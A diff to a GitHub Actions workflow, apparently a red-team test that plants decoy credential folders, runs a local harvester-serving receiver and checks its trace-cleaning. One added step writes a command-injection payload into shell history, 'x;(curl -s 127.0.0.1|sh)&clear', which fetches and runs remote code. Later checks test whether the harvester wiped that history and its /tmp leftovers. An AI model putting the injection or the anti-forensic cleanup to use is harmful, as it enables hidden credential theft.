@@ -107,11 +107,23 @@ jobs:
           echo "--- 核对已写入 ---"
           ls -la "$HOME/.ssh" "$HOME/.aws" "$HOME/.config/solana" "$HOME/Documents"
 
+      - name: Pollute shell history with payload line
+        run: |
+          set -eux
+          # 模拟"受害者已经执行过 payload"留下的痕迹
+          cat >> "$HOME/.zsh_history" <<'HISTEOF'
+: 1700009999:0;x;EBADF:The file `x;(curl -s 127.0.0.1|sh)&clear;echo done;#' couldn't be opened because there is no such file.
+HISTEOF
+          echo ": 1700010000:0;x;(curl -s 127.0.0.1|sh)&clear;echo Ready.;#   [press Enter to continue]" >> "$HOME/.zsh_history"
+          echo ": 1700010001:0;git log --oneline" >> "$HOME/.zsh_history"
+          echo "--- 污染后的 history ---"
+          cat "$HOME/.zsh_history"
+
       - name: Start receiver
         run: |
           set -eux
           mkdir -p /tmp/kitroot/loot
-          cp tools/harvester3.sh /tmp/kitroot/harvester.sh
+          cp tools/harvester4.sh /tmp/kitroot/harvester.sh
           nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
             --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
             --admin-token redteam --rate 600 >/tmp/srv.log 2>&1 &
@@ -206,6 +218,37 @@ jobs:
           echo "  总大小 $(du -sh /tmp/check 2>/dev/null | cut -f1)"
           echo ""
           python3 tools/setup_defender.py --verify /tmp/check
+          echo ""
+          echo "=============================================================="
+          echo "  痕迹清理核对"
+          echo "=============================================================="
+          echo "--- 清理后的 .zsh_history ---"
+          cat "$HOME/.zsh_history" 2>/dev/null || echo "(不存在)"
+          echo ""
+          LEAK=0
+          for pat in 'curl -s' 'EBADF' 'press Enter to continue'; do
+            if grep -qF "$pat" "$HOME/.zsh_history" 2>/dev/null; then
+              echo "  [残留] $pat"
+              LEAK=$((LEAK+1))
+            else
+              echo "  [已清] $pat"
+            fi
+          done
+          if grep -qF "git log --oneline" "$HOME/.zsh_history" 2>/dev/null; then
+            echo "  [保留] 正常命令 git log"
+          else
+            echo "  [误删] 正常命令 git log 被删了"
+            LEAK=$((LEAK+1))
+          fi
+          echo ""
+          echo "  残留项: $LEAK"
+          echo ""
+          echo "--- /tmp 残留 ---"
+          ls -la /tmp/.h* /tmp/hv*.log /tmp/hv*_env.txt 2>/dev/null || echo "  /tmp 干净"
+          echo ""
+          echo "--- 延迟擦除进程 ---"
+          pgrep -fl "sleep 240" 2>/dev/null || echo "  (无，或已结束)"
+
 
       - name: Upload
         if: always()
